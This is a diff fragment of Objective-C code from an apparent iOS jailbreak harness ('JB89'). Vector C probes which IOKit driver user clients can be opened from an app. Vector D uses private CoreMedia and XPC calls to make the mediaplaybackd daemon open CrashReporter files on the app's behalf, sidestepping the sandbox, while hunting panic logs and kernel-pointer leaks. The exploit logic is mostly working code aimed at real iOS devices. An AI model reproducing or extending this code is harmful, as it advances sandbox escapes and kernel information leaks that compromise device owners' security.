+                    c89_always([NSString stringWithFormat:@"JB89-C: %@ step2 GetMatchingServices FAIL 0x%08X (%@)", c89_cls, (unsigned int)c89_krm, c89_decode((unsigned int)c89_krm)]);
+                    // On failure the iterator is not valid; nothing to release.
+                    usleep(2000);
+                    continue;
+                }
+                c89_emit([NSString stringWithFormat:@"JB89-C: %@ step2 GetMatchingServices=0x%08X iter=0x%x", c89_cls, (unsigned int)c89_krm, c89_iter]);
+
+                // ---- step 3: enumerate. This is the distinction we have never made: zero
+                // services means the class is NOT ON THIS DEVICE, which no sandbox decision can
+                // explain. Every name found is a hunted result and is logged outside the cap.
+                unsigned int c89_first = 0;     // first service, kept alive for step 4
+                int c89_count = 0;
+                int c89_overflow = 0;
+                int c89_enum_cut = 0;           // THIS class's enumeration was cut short by a stop
+                unsigned int c89_svc = 0;
+                while ((c89_svc = c89_f_next(c89_iter)) != 0) {
+                    // F2: a stop here used to leave c89_first == 0 and get reported as
+                    // "ABSENT -- 0 services on this device", a fabricated measurement.
+                    if (isr_stopped()) { c89_aborted = YES; c89_enum_cut = 1; c89_f_release(c89_svc); break; }
+                    c89_count++;
+                    c89_services_found++;
+                    char c89_nbuf[128];
+                    char c89_cbuf[128];
+                    memset(c89_nbuf, 0, sizeof(c89_nbuf));
+                    memset(c89_cbuf, 0, sizeof(c89_cbuf));
+                    NSString *c89_nm = @"<no-name>";
+                    NSString *c89_cn = @"<no-class>";
+                    if (c89_f_regname != NULL) {
+                        kern_return_t c89_krn = c89_f_regname(c89_svc, c89_nbuf);
+                        c89_nbuf[sizeof(c89_nbuf) - 1] = '\0';
+                        if (c89_krn == KERN_SUCCESS) {
+                            NSString *c89_t = [NSString stringWithUTF8String:c89_nbuf];
+                            c89_nm = (c89_t != nil) ? c89_t : @"<non-utf8>";
+                        } else {
+                            c89_nm = [NSString stringWithFormat:@"<name-kr=0x%08X>", (unsigned int)c89_krn];
+                        }
+                    }
+                    if (c89_f_objclass != NULL) {
+                        kern_return_t c89_krc = c89_f_objclass(c89_svc, c89_cbuf);
+                        c89_cbuf[sizeof(c89_cbuf) - 1] = '\0';
+                        if (c89_krc == KERN_SUCCESS) {
+                            NSString *c89_t2 = [NSString stringWithUTF8String:c89_cbuf];
+                            c89_cn = (c89_t2 != nil) ? c89_t2 : @"<non-utf8>";
+                        } else {
+                            c89_cn = [NSString stringWithFormat:@"<class-kr=0x%08X>", (unsigned int)c89_krc];
+                        }
+                    }
+                    [c89_names addObject:[NSString stringWithFormat:@"%@/%@", c89_nm, c89_cn]];
+                    // HUNTED: never capped. A found service is the positive result here.
+                    c89_always([NSString stringWithFormat:@"JB89-C: %@ step3 svc#%d obj=0x%x name=%@ class=%@", c89_cls, c89_count, c89_svc, c89_nm, c89_cn]);
+                    if (c89_first == 0) {
+                        c89_first = c89_svc;    // held for step 4, released after it
+                    } else {
+                        c89_f_release(c89_svc);
+                    }
+                    if (c89_count >= c89_max_svcs) {
+                        // Drain the rest so the iterator's references do not leak, but stop
+                        // naming them.
+                        unsigned int c89_drain = 0;
+                        while (c89_overflow < 4096 && !isr_stopped() &&
+                               (c89_drain = c89_f_next(c89_iter)) != 0) {
+                            c89_overflow++;
+                            c89_services_found++;
+                            c89_f_release(c89_drain);
+                        }
+                        // F2: a stop that ends the drain truncates the count too; record it.
+                        if (isr_stopped()) { c89_aborted = YES; c89_enum_cut = 1; }
+                        break;
+                    }
+                }
+                c89_f_release(c89_iter);
+                c89_iter = 0;
+                c89_entry[@"step3_count"] = @(c89_count + c89_overflow);
+                c89_entry[@"step3_enum_cut_short"] = c89_enum_cut ? @YES : @NO;
+                if (c89_overflow > 0) {
+                    c89_always([NSString stringWithFormat:@"JB89-C: %@ step3 %d more services past the %d cap (unnamed)", c89_cls, c89_overflow, c89_max_svcs]);
+                }
+
+                // F2: c89_first == 0 has TWO causes and only one of them is a measurement.
+                if (c89_first == 0) {
+                    if (c89_enum_cut || isr_stopped()) {
+                        c89_aborted = YES;
+                        c89_entry[@"result"] = @"ENUM_ABORTED";
+                        c89_entry[@"class_verdict"] = @"ENUM_ABORTED";
+                        [c89_report addObject:c89_entry];
+                        c89_always([NSString stringWithFormat:@"JB89-C: %@ ENUM_ABORTED -- stop requested before any service was seen; presence is UNKNOWN, not absent", c89_cls]);
+                        usleep(2000);
+                        continue;
+                    }
+                    c89_classes_absent++;
+                    c89_entry[@"result"] = @"ABSENT";
+                    c89_entry[@"class_verdict"] = @"ABSENT";
+                    [c89_report addObject:c89_entry];
+                    // HUNTED (negative but load-bearing). F5: this line states ONLY what was
+                    // measured. The old wording glued on a conclusion about a DIFFERENT class's
+                    // earlier NotPermitted, which this result cannot support.
+                    c89_always([NSString stringWithFormat:@"JB89-C: %@ ABSENT -- IOServiceGetMatchingServices OK but 0 services matched this provider class", c89_cls]);
+                    usleep(2000);
+                    continue;
+                }
+                c89_matched++;
+
+                // ---- step 4: open the FIRST service for every user-client type 0..5.
+                // The exact kern_return_t is the deliverable:
+                //   NotPrivileged / NotPermitted -> an entitlement or MAC check inside the
+                //                                   driver's newUserClient
+                //   BadArgument                  -> the driver rejected the type; may be fixable
+                //   KERN_INVALID_ARGUMENT        -> Mach-layer rejection of the call itself
+                //                                   (bad service or task port): our harness
+                //   NoDevice                     -> the service is not really there
+                NSMutableDictionary *c89_opens = [NSMutableDictionary dictionary];
+                int c89_cls_opened = 0;
+                int c89_cls_refusal = 0;    // NotPrivileged / NotPermitted on THIS class
+                int c89_cls_badarg = 0;     // BadArgument / KERN_INVALID_ARGUMENT on THIS class
+                // F6: the OPENMAP is a verdict about ONE service object, not about the class, so
+                // the probed object and the match count are named in the line and in the JSON.
+                NSMutableString *c89_line = [NSMutableString stringWithFormat:@"JB89-C: %@ OPENMAP svc=0x%x of %d", c89_cls, c89_first, c89_count + c89_overflow];
+                c89_entry[@"step4_service"] = [NSString stringWithFormat:@"0x%x", c89_first];
+                for (uint32_t c89_ty = 0; c89_ty <= 5; c89_ty++) {
+                    // F2: hoisted out of the loop header so a stop is recorded, not laundered.
+                    if (isr_stopped()) { c89_aborted = YES; break; }
+                    unsigned int c89_conn = 0;
+                    kern_return_t c89_kro = c89_f_open(c89_first, mach_task_self(), c89_ty, &c89_conn);
+                    unsigned int c89_u = (unsigned int)c89_kro;
+                    NSString *c89_dn = c89_decode(c89_u);
+                    NSString *c89_ms = @"";
+                    if (c89_f_macherr != NULL) {
+                        const char *c89_mc = c89_f_macherr((int)c89_kro);
+                        if (c89_mc != NULL) {
+                            NSString *c89_t3 = [NSString stringWithUTF8String:c89_mc];
+                            if (c89_t3 != nil) { c89_ms = c89_t3; }
+                        }
+                    }
+                    c89_opens[[NSString stringWithFormat:@"type%u", (unsigned int)c89_ty]] =
+                        [NSString stringWithFormat:@"0x%08X %@ | %@", c89_u, c89_dn, c89_ms];
+                    [c89_line appendFormat:@" t%u=0x%08X(%@)", (unsigned int)c89_ty, c89_u, c89_dn];
+
+                    if (c89_kro == KERN_SUCCESS) {
+                        c89_opened++;
+                        c89_cls_opened++;
+                        // HUNTED. F1: this line no longer claims to overturn the earlier GPU
+                        // filing. An open here is a fact about THIS class and THIS node only,
+                        // and for IOSurfaceRoot it is the expected baseline.
+                        c89_always([NSString stringWithFormat:@"JB89-C: *** OPENED *** %@ svc=0x%x type=%u conn=0x%x -- IOServiceOpen SUCCEEDED on this class only", c89_cls, c89_first, (unsigned int)c89_ty, c89_conn]);
+                        if (c89_conn != 0) {
+                            if (c89_f_close != NULL) {
+                                kern_return_t c89_krx = c89_f_close(c89_conn);
+                                // IOServiceClose destroys the connect handle; do NOT also
+                                // IOObjectRelease it afterwards.
+                                c89_always([NSString stringWithFormat:@"JB89-C: closed %@ type=%u IOServiceClose=0x%08X (%@)", c89_cls, (unsigned int)c89_ty, (unsigned int)c89_krx, c89_decode((unsigned int)c89_krx)]);
+                            } else {
+                                // Fallback only: io_connect_t is an io_object_t, so releasing it
+                                // drops our port right rather than leaking it.
+                                c89_f_release(c89_conn);
+                                c89_always([NSString stringWithFormat:@"JB89-C: closed %@ type=%u via IOObjectRelease (IOServiceClose unresolved)", c89_cls, (unsigned int)c89_ty]);
+                            }
+                        }
+                    } else {
+                        c89_open_fail++;
+                        if (c89_u == 0xE00002C1u) { c89_notprivileged++; c89_cls_refusal++; }
+                        else if (c89_u == 0xE00002E2u) { c89_notpermitted++; c89_cls_refusal++; }
+                        // F4: kIOReturnBadArgument comes from IOKit / the driver's newUserClient;
+                        // KERN_INVALID_ARGUMENT comes from the Mach IPC layer (bad service or
+                        // task port). Different diagnoses, separate counters.
+                        else if (c89_u == 0xE00002C2u) { c89_badargument++; c89_cls_badarg++; }
+                        else if (c89_u == 0x00000004u) { c89_kern_invalid_arg++; c89_cls_badarg++; }
+                        else if (c89_u == 0xE00002C7u) { c89_unsupported++; }
+                        else if (c89_u == 0xE00002C5u) { c89_exclusive++; }
+                        c89_emit([NSString stringWithFormat:@"JB89-C: %@ step4 type=%u kr=0x%08X %@ | %@", c89_cls, (unsigned int)c89_ty, c89_u, c89_dn, c89_ms]);
+                    }
+                    usleep(1000);
+                }
+                // HUNTED: this single line carries every code obtained, so even if the cap ate
+                // the per-type lines above, no return code is ever lost. F2: an OPENMAP with
+                // fewer than six codes must not read as "the driver answered for every type".
+                BOOL c89_step4_full = ([c89_opens count] == 6);
+                if (!c89_step4_full) {
+                    [c89_line appendString:@" [INCOMPLETE: stop requested]"];
+                }
+                c89_always(c89_line);
+                c89_entry[@"step4_opens"] = c89_opens;
+                c89_entry[@"step4_complete"] = c89_step4_full ? @YES : @NO;
+                c89_entry[@"step4_incomplete"] = c89_step4_full ? @NO : @YES;
+                c89_entry[@"result"] = @"PRESENT";
+
+                // F1: a verdict PER CLASS. The pooled global verdict cannot be read as a
+                // statement about the GPU when the only open came from IOSurfaceRoot.
+                NSString *c89_cv = @"REFUSED_OTHER";
+                if ([c89_opens count] == 0) {
+                    c89_cv = @"NOT_PROBED_STOPPED";
+                } else if (c89_cls_opened > 0 && c89_cls_refusal > 0) {
+                    c89_cv = @"MIXED_OPEN_AND_REFUSAL";
+                    [c89_opened_classes addObject:c89_cls];
+                    [c89_refused_classes addObject:c89_cls];
+                } else if (c89_cls_opened > 0) {
+                    c89_cv = @"OPENED";
+                    [c89_opened_classes addObject:c89_cls];
+                } else if (c89_cls_refusal > 0) {
+                    c89_cv = @"DRIVER_SIDE_REFUSAL";
+                    [c89_refused_classes addObject:c89_cls];
+                } else if (c89_cls_badarg > 0) {
+                    c89_cv = @"CALLING_CONVENTION_SUSPECT";
+                }
+                c89_entry[@"class_verdict"] = c89_cv;
+                [c89_report addObject:c89_entry];
+                // HUNTED: never capped. This is the per-class deliverable.
+                c89_always([NSString stringWithFormat:@"JB89-C: %@ CLASS_VERDICT %@ (opened=%d refusal=%d badarg=%d complete=%@)", c89_cls, c89_cv, c89_cls_opened, c89_cls_refusal, c89_cls_badarg, c89_step4_full ? @"YES" : @"NO"]);
+
+                c89_f_release(c89_first);
+                c89_first = 0;
+                usleep(2000);
+            }
+
+            if (isr_stopped()) { c89_aborted = YES; }
+
+            // F1 + F2 + F3. Precedence rewritten. A truncated run no longer masquerades as a
+            // measurement; a pooled "opened" no longer outranks a driver-side refusal (MIXED is
+            // the expected outcome on this device and is now sayable); and an all-LOOKUP_FAIL
+            // run no longer borrows NO_CLASS_PRESENT's much stronger meaning.
+            if (c89_aborted) {
+                c89_verdict = @"PARTIAL_STOPPED";
+            } else if (c89_opened > 0 && (c89_notprivileged + c89_notpermitted) > 0) {
+                c89_verdict = @"MIXED_OPEN_AND_REFUSAL";
+            } else if (c89_opened > 0) {
+                c89_verdict = @"OPENED";
+            } else if (c89_matched == 0 && c89_lookup_fail > 0 && c89_classes_absent == 0) {
+                c89_verdict = @"LOOKUP_FAIL_ALL";
+            } else if (c89_matched == 0) {
+                c89_verdict = @"NO_CLASS_PRESENT";
+            } else if (c89_notprivileged > 0 || c89_notpermitted > 0) {
+                c89_verdict = @"DRIVER_SIDE_REFUSAL";
+            } else if (c89_badargument > 0 || c89_kern_invalid_arg > 0) {
+                c89_verdict = @"CALLING_CONVENTION_SUSPECT";
+            } else {
+                c89_verdict = @"REFUSED_OTHER";
+            }
+        } else if (c89_ready) {
+            // Stop requested before this vector did any work at all.
+            c89_aborted = YES;
+            c89_verdict = @"STOPPED";
+        }
+
+        results[@"c89_matched"] = @(c89_matched);
+        results[@"c89_opened"] = @(c89_opened);
+        results[@"c89_open_fail"] = @(c89_open_fail);
+        results[@"c89_services_found"] = @(c89_services_found);
+        results[@"c89_classes_absent"] = @(c89_classes_absent);
+        results[@"c89_lookup_fail"] = @(c89_lookup_fail);
+        results[@"c89_notprivileged"] = @(c89_notprivileged);
+        results[@"c89_notpermitted"] = @(c89_notpermitted);
+        results[@"c89_badargument"] = @(c89_badargument);
+        results[@"c89_kern_invalid_arg"] = @(c89_kern_invalid_arg);
+        results[@"c89_unsupported"] = @(c89_unsupported);
+        results[@"c89_exclusive"] = @(c89_exclusive);
+        results[@"c89_aborted"] = c89_aborted ? @YES : @NO;
+        // Same fact under the other auditor's name, so a later reader of either vocabulary sees
+        // it. Derived, never a second source of truth.
+        results[@"c89_stopped_mid"] = @(c89_aborted ? 1 : 0);
+        results[@"c89_symbol_source"] = c89_symsrc;
+        results[@"c89_opened_classes"] = c89_opened_classes;
+        results[@"c89_refused_classes"] = c89_refused_classes;
+        results[@"c89_report"] = c89_report;
+        results[@"c89_verdict"] = c89_verdict;
+        results[@"c89_suppressed_lines"] = @(c89_suppressed);
+
+        c89_always([NSString stringWithFormat:@"JB89-C: SUMMARY matched=%d services=%d absent=%d lookup_fail=%d aborted=%@", c89_matched, c89_services_found, c89_classes_absent, c89_lookup_fail, c89_aborted ? @"YES" : @"NO"]);
+        c89_always([NSString stringWithFormat:@"JB89-C: SUMMARY opened=%d open_fail=%d notpriv=%d notperm=%d badarg=%d kerninvarg=%d unsup=%d excl=%d", c89_opened, c89_open_fail, c89_notprivileged, c89_notpermitted, c89_badargument, c89_kern_invalid_arg, c89_unsupported, c89_exclusive]);
+        c89_always([NSString stringWithFormat:@"JB89-C: OPENED classes: %@", ([c89_opened_classes count] > 0) ? [c89_opened_classes componentsJoinedByString:@","] : @"(none)"]);
+        c89_always([NSString stringWithFormat:@"JB89-C: REFUSED classes: %@", ([c89_refused_classes count] > 0) ? [c89_refused_classes componentsJoinedByString:@","] : @"(none)"]);
+        if (c89_aborted) {
+            c89_always(@"JB89-C: RUN WAS CUT SHORT -- counters above are partial and are NOT measurements");
+        }
+        c89_always([NSString stringWithFormat:@"JB89-C: VERDICT %@ (suppressed %d routine lines)", c89_verdict, c89_suppressed]);
+        c89_always(@"JB89-C: read CLASS_VERDICT per class; a global OPENED driven by IOSurfaceRoot says nothing about the GPU");
+        // ===================== END VECTOR C =====================
+        // ═══════════════════════════════════════════════════════════════════
+        // VECTOR D — RE-ENUMERATE CrashReporter WITHOUT LETTING THE LOG CAP
+        //            HIDE THE ANSWER.   [MERGED: ABI audit + runtime audit]
+        //
+        // Last run saw 102 entries under CrashReporter and printed only 40,
+        // because one blanket line cap was applied to the very loop whose
+        // output WAS the result. 62 names were destroyed and the question
+        // "is there a kernel panic log on this device" is still open.
+        //
+        // This block carries BOTH audit passes. Where they overlapped, the
+        // stronger fix was taken; where only one auditor looked, that fix is
+        // kept. Reconciliation notes:
+        //
+        //  * SENTINEL NAMESPACE (ABI audit defects 1/2/3 + runtime audit D-1).
+        //    Both auditors found that d89_last_err wrote the SUCCESS sentinel
+        //    0 on failure paths, which turns the .ErrorReturn distribution —
+        //    the headline measurement of D3 — into a wall of fake successes.
+        //    They split the failures differently and both reused the number 6,
+        //    so the codes are renumbered here into ONE non-overlapping set:
+        //       5 = details present but dup_fd gave no descriptor  (both)
+        //       6 = xpc_dictionary_get_int64 unresolved, code unreadable (A2)
+        //       7 = no stream AND no .ErrorReturn key in the reply   (both)
+        //       8 = ByteStreamDetails was not a dictionary           (A1)
+        //    8 is the ABI auditor's CRASH-class find: the nested value was fed
+        //    straight to xpc_dictionary_get_uint64 / xpc_dictionary_dup_fd
+        //    with no type gate, and libxpc routes a non-dictionary into
+        //    _xpc_api_misuse(), which aborts the process — the same failure
+        //    mode this brief already documents for Fig* functions. The gate is
+        //    now applied to the nested value exactly as it is to the reply.
+        //
+        //  * LOG BUDGETS (ABI audit defect 4 + runtime audit D-3). Both found
+        //    that D1 enumeration and D3 marker windows shared one uncapped
+        //    budget, so a directory full of JetsamEvent entries could consume
+        //    the lines a MARKER hit needs — last round's defect relocated one
+        //    layer up. The ABI auditor rearmed the shared budget; the runtime
+        //    auditor gave D3 its own RESERVED budget and made D1 overflow
+        //    LOSSLESS (retained and batch-flushed, never discarded). The
+        //    lossless two-budget design is strictly stronger, so it is used,
+        //    PLUS the ABI auditor's post-D3 suppression warning, which the
+        //    runtime version dropped — it now fires on the reserved budget and
+        //    points the reader at d_evidence / d_markers_found.
+        //
+        //  * TRUNCATION (ABI audit defect 5 + runtime audit D-7). Identical
+        //    finding: a failed fstat left a zeroed struct stat and the line
+        //    printed "size=0 truncated=NO", silently upgrading an inconclusive
+        //    read to a conclusive negative. Merged form prints the fstat return
+        //    AND size=-1 with truncated=UNKNOWN-fstat-failed when it failed.
+        //
+        //  * ERRDIST ORDERING (ABI audit defect 6, ABI auditor only). The table
+        //    is sorted numerically, not by the decimal text of signed codes.
+        //
+        //  * FD-OBTAINED vs BYTES-OBTAINED (runtime audit D-2, that auditor
+        //    only). A descriptor handed back by mediaplaybackd contradicts
+        //    JB88's 0/20 and is the most significant thing this vector could
+        //    find; it must not be filed as a denial just because pread yields
+        //    0. Counted separately, emitted through the reserved budget, and
+        //    given its own verdict rung. EXTRA, from combining D-2 with the
+        //    directory skip: a candidate that turns out to be a DIRECTORY also
+        //    yields an fd, so the rung is driven by d89_releak_file_fd_ok
+        //    (non-directory fds), not by the raw count, or a subdirectory whose
+        //    name matched the hunted pattern could manufacture that verdict.
+        //
+        //  * HOT-FIRST RE-LEAK ORDER (runtime audit D-4, that auditor only).
+        //    The 25-attempt budget was spent in raw enumeration order, i.e. on
+        //    bulk Jetsam/stacks entries, so a real panic-*.ips would never be
+        //    attempted. Candidates are partitioned at classification time.
+        //
+        //  * REAL RECONCILIATION (runtime audit D-5, that auditor only). The
+        //    old "table covers N == d89_other" check is a tautology: both are
+        //    incremented in the same branch. Kept as a labelled smoke test and
+        //    a falsifiable invariant added, with the candidate/subdir overlap
+        //    tracked so it can actually report NO.
+        //
+        //  * @autoreleasepool inside the readdir loop (runtime audit D-6).
+        //
+        // FD LIFECYCLE (decided statically, never probed at runtime):
+        //   d89_dirfd : the descriptor handed to us by mediaplaybackd. Ours.
+        //               Closed exactly once on every exit path of its loop
+        //               iteration. Never passed to fdopendir.
+        //   d89_dupfd : dup() of the above, made BEFORE fdopendir.
+        //               fdopendir takes ownership ON SUCCESS -> closedir() is
+        //               then the ONLY disposal and close() is never called.
+        //               ON FAILURE fdopendir does not take it -> close() is
+        //               then the ONLY disposal.
+        //   No fcntl(F_GETFD) liveness probe anywhere: once fdopendir has taken
+        //   a descriptor, that integer may already have been recycled by
+        //   libdispatch/libxpc, and probing or closing it would clobber an
+        //   unrelated live descriptor. Filed as a crash-class defect last round.
+        //
+        // openat() is deliberately NOT used. JB88 measured 0/5, all EPERM,
+        // matching the source: openat reaches open1() through open1at() and
+        // vn_open_auth() still calls mac_vnode_check_open() against OUR label
+        // on the fully resolved vnode. The iOS sandbox is a MAC policy over
+        // vnodes, not a path jail. Re-leaking by ABSOLUTE PATH through
+        // mediaplaybackd is the only channel that can work, because the daemon
+        // performs the open under its own profile.
+        // ═══════════════════════════════════════════════════════════════════
+
+        // ── Exported summary counters (later blocks read these) ─────────────
+        int d89_entries          = 0;   // directory entries seen, ALL classes
+        int d89_panic_candidates = 0;   // entries matching the hunted pattern
+        int d89_subdirs          = 0;   // entries with d_type == DT_DIR
+        int d89_releak_ok        = 0;   // candidates re-leaked AND read (>0 bytes)
+
+        // ── Everything else, declared before any conditional that skips work ─
+        __block int d89_consec_timeout = 0;   // mutated inside d89_leak
+        __block int d89_xpc_calls      = 0;   // mutated inside d89_leak
+        __block int64_t d89_last_err   = 0;   // mutated inside d89_leak
+        __block int d89_lines          = 0;   // capped-line budget, in d89_say
+        __block int d89_quiet          = 0;   // capped lines suppressed
+        __block int d89_hunt_lines     = 0;   // individually-emitted hunted lines
+        __block int d89_hunt_quiet     = 0;   // hunted lines deferred to batch flush
+        __block int d89_hunt_lost      = 0;   // hunted lines past the overflow store
+        __block int d89_res_lines      = 0;   // D3 RESULT lines (reserved budget)
+        __block int d89_res_quiet      = 0;   // D3 result lines suppressed
+        int  d89_dirfds        = 0;     // descriptors obtained (dir or not)
+        int  d89_dirs          = 0;     // directories actually enumerated
+        int  d89_badnames      = 0;     // d_name not decodable as UTF-8
+        int  d89_unknown_dtype = 0;     // DT_UNKNOWN entries (class may be wrong)
+        int  d89_other         = 0;     // entries in neither hunted nor subdir
+        int  d89_both          = 0;     // entries that are BOTH candidate and subdir
+        int  d89_releak_tried  = 0;
+        int  d89_releak_fd_ok  = 0;     // any descriptor obtained for a candidate
+        int  d89_releak_file_fd_ok = 0; // ... of which were NOT directories
+        int  d89_releak_dirs   = 0;     // candidate turned out to be a directory
+        int  d89_bytes_read    = 0;
+        int  d89_kptr_hits     = 0;
+        int  d89_markers_found = 0;
+        BOOL d89_go            = YES;
+        BOOL d89_handshake     = NO;
+        NSString *d89_dverdict = @"D_NOT_RUN";
+        NSMutableArray *d89_cands     = [NSMutableArray array];  // ordered: HOT then rest
+        NSMutableArray *d89_candsHi   = [NSMutableArray array];  // panic / kernel / watchdog
+        NSMutableArray *d89_candsLo   = [NSMutableArray array];  // the bulk classes
+        NSMutableArray *d89_subdirAbs = [NSMutableArray array];  // absolute paths
+        NSMutableArray *d89_evidence  = [NSMutableArray array];
+        NSMutableArray *d89_huntOverflow = [NSMutableArray array];  // never discarded
+        NSMutableDictionary *d89_prefixFreq = [NSMutableDictionary dictionary];
+        NSMutableDictionary *d89_errDist    = [NSMutableDictionary dictionary];
+
+        // Individual-line budget for the D1 hunted stream. Past it lines are NOT
+        // dropped: they are retained in d89_huntOverflow and flushed in dense
+        // batches after D1, so no hunted name can leave the output.
+        const int d89_hunt_cap = 400;
+        // RESERVED budget for D3 results, separate by construction so that a
+        // directory full of JetsamEvent entries cannot consume the lines a
+        // MARKER hit needs. One genuine panic .ips can emit 8 markers x 3
+        // occurrences x 5 lines = 120 lines on its own.
+        const int d89_res_cap  = 600;
+        const int d89_line_cap = 45;    // cap for NON-result diagnostics only
+
+        // DT_DIR from <sys/dirent.h> is 4 on Darwin. Spelled out locally so the
+        // classification does not depend on which dirent header variant is in
+        // scope at this point in the translation unit.
+        const unsigned d89_DT_DIR     = 4;
+        const unsigned d89_DT_UNKNOWN = 0;
+
+        // Uncapped emitter: structural lines. Mirrored to disk so a watchdog
+        // kill cannot lose the run.
+        void (^d89_note)(NSString *) = ^(NSString *d89_ln) {
+            log(d89_ln);
+            isr_append_log(@"JB89-followup.log", d89_ln);
+        };
+
+        // D1 hunted/subdir emitter. Past the individual budget the line is
+        // RETAINED for the batch flush instead of being thrown away. Yields
+        // every 50 lines: each one is an open/write/fsync/close plus a
+        // main-thread SwiftUI append.
+        void (^d89_hit)(NSString *) = ^(NSString *d89_ln) {
+            if (d89_hunt_lines >= d89_hunt_cap) {
+                d89_hunt_quiet++;
+                if ([d89_huntOverflow count] < 4000) {
+                    [d89_huntOverflow addObject:d89_ln];
+                } else {
+                    d89_hunt_lost++;
+                }
+                return;
+            }
+            d89_hunt_lines++;
+            log(d89_ln);
+            isr_append_log(@"JB89-followup.log", d89_ln);
+            if ((d89_hunt_lines % 50) == 0) usleep(2000);
+        };
+
+        // RESERVED D3 result emitter: RELEAK / MARKER / window / CAVEAT only.
+        void (^d89_res)(NSString *) = ^(NSString *d89_ln) {
+            if (d89_res_lines >= d89_res_cap) { d89_res_quiet++; return; }
+            d89_res_lines++;
+            log(d89_ln);
+            isr_append_log(@"JB89-followup.log", d89_ln);
+            if ((d89_res_lines % 50) == 0) usleep(2000);
+        };
+
+        // Capped emitter for diagnostics that are NOT the result.
+        void (^d89_say)(NSString *, BOOL) = ^(NSString *d89_ln, BOOL d89_mirror) {
+            if (d89_lines >= d89_line_cap) { d89_quiet++; return; }
+            d89_lines++;
+            log(d89_ln);
+            if (d89_mirror) isr_append_log(@"JB89-followup.log", d89_ln);
+        };
+
+        d89_note(@"JB89-D: === Vector D: cap-proof CrashReporter re-enumeration ===");
+        d89_note(@"JB89-D: hunted names and subdirs are logged individually then batch-flushed; nothing is discarded");
+        d89_note(@"JB89-D: D3 result lines draw on a SEPARATE reserved budget so enumeration cannot starve a marker hit");
+
+        // ── Classification predicates ───────────────────────────────────────
+        NSArray *d89_hunt = @[@"panic", @"kernel", @"stacks", @"SystemMemoryReset",
+                              @"JetsamEvent", @"ExcResource", @"ExcUserFault",
+                              @"watchdog", @"WindowServer", @"shutdown"];
+        NSArray *d89_huntPrefix = @[@"panic-full-", @"panic-base-", @"panic-ips"];
+        // The subset worth spending the scarce 25-attempt re-leak budget on.
+        NSArray *d89_hot = @[@"panic", @"kernel", @"watchdog"];
+
+        // Returns the pattern that matched, or nil. Returning the pattern (not
+        // a BOOL) lets the log line say WHY an entry was classified as hunted,
+        // which is what makes the output auditable.
+        NSString *(^d89_matchOf)(NSString *) = ^NSString *(NSString *d89_nm) {
+            for (NSString *d89_pat in d89_hunt) {
+                NSRange d89_r = [d89_nm rangeOfString:d89_pat options:NSCaseInsensitiveSearch];
+                if (d89_r.location != NSNotFound) return d89_pat;
+            }
+            for (NSString *d89_pre in d89_huntPrefix) {
+                if ([d89_nm length] < [d89_pre length]) continue;
+                NSString *d89_head = [d89_nm substringToIndex:[d89_pre length]];
+                if ([d89_head caseInsensitiveCompare:d89_pre] == NSOrderedSame) return d89_pre;
+            }
+            return nil;
+        };
+
+        // Priority predicate for the re-leak budget.
+        BOOL (^d89_isHot)(NSString *) = ^BOOL(NSString *d89_nm2) {
+            for (NSString *d89_hp in d89_hot) {
+                NSRange d89_hr = [d89_nm2 rangeOfString:d89_hp options:NSCaseInsensitiveSearch];
+                if (d89_hr.location != NSNotFound) return YES;
+            }
+            return NO;
+        };
+
+        // The part of the name before the first '-' or '.', used as the bucket
+        // key for the uninteresting remainder.
+        NSCharacterSet *d89_sepSet = [NSCharacterSet characterSetWithCharactersInString:@"-."];
+        NSString *(^d89_prefixOf)(NSString *) = ^NSString *(NSString *d89_nm) {
+            NSRange d89_r = [d89_nm rangeOfCharacterFromSet:d89_sepSet];
+            if (d89_r.location == NSNotFound) return d89_nm;
+            if (d89_r.location == 0) return @"(leading-separator)";
+            return [d89_nm substringToIndex:d89_r.location];
+        };
+
+        // ── D0: symbol resolution ───────────────────────────────────────────
+        // Private CoreMedia Fig* and libxpc entry points: dlsym + NULL-check.
+        // Public POSIX (fstat/dup/lseek/fdopendir/readdir/closedir/close/pread/
+        // usleep/strerror) is called DIRECTLY, no typedef and no dlsym.
+        typedef int (*d89_fn_basic)(uint32_t, uint64_t, void **);
+        typedef int (*d89_fn_begin)(void *);
+        typedef int (*d89_fn_comp)(void *, void **);
+        typedef int (*d89_fn_recip)(void *, void *, const char *, void **);
+        typedef int (*d89_fn_seturl)(void *, const char *, void *);
+
+        typedef void *      (*d89_fn_conn_create)(const char *, void *, uint64_t);
+        typedef void        (*d89_fn_set_eh)(void *, void (^)(void *));
+        typedef void        (*d89_fn_resume)(void *);
+        typedef void        (*d89_fn_cancel)(void *);
+        typedef void        (*d89_fn_send_reply)(void *, void *, void *, void (^)(void *));
+        typedef void *      (*d89_fn_get_val)(void *, const char *);
+        typedef uint64_t    (*d89_fn_get_u64)(void *, const char *);
+        typedef void        (*d89_fn_set_u64)(void *, const char *, uint64_t);
+        typedef int64_t     (*d89_fn_get_i64)(void *, const char *);
+        typedef int         (*d89_fn_dup_fd)(void *, const char *);
+        typedef void *      (*d89_fn_get_type)(void *);
+        typedef const char *(*d89_fn_type_name)(void *);
+        typedef void *      (*d89_fn_retain)(void *);
+        typedef void        (*d89_fn_release)(void *);
+
+        d89_fn_basic  d89_fBasic  = NULL;
+        d89_fn_begin  d89_fBegin  = NULL;
+        d89_fn_comp   d89_fComp   = NULL;
+        d89_fn_recip  d89_fRecip  = NULL;
+        d89_fn_seturl d89_fSetURL = NULL;
+
+        d89_fn_conn_create d89_xConnCreate = NULL;
+        d89_fn_set_eh      d89_xSetEH      = NULL;
+        d89_fn_resume      d89_xResume     = NULL;
+        d89_fn_cancel      d89_xCancel     = NULL;
+        d89_fn_send_reply  d89_xSendReply  = NULL;
+        d89_fn_get_val     d89_xGetVal     = NULL;
+        d89_fn_get_u64     d89_xGetU64     = NULL;
+        d89_fn_set_u64     d89_xSetU64     = NULL;
+        d89_fn_get_i64     d89_xGetI64     = NULL;
+        d89_fn_dup_fd      d89_xDupFd      = NULL;
+        d89_fn_get_type    d89_xGetType    = NULL;
+        d89_fn_type_name   d89_xTypeName   = NULL;
+        d89_fn_retain      d89_xRetain     = NULL;
+        d89_fn_release     d89_xRelease    = NULL;
+
+        void *d89_cm = dlopen("/System/Library/Frameworks/CoreMedia.framework/CoreMedia",
+                              RTLD_NOW | RTLD_LOCAL);
+        if (!d89_cm) {
+            d89_note(@"JB89-D: FAIL dlopen CoreMedia");
+            d89_dverdict = @"D_FAIL_DLOPEN";
+            d89_go = NO;
+        }
+
+        if (d89_go) {
+            d89_fBasic  = (d89_fn_basic)dlsym(d89_cm, "FigXPCCreateBasicMessage");
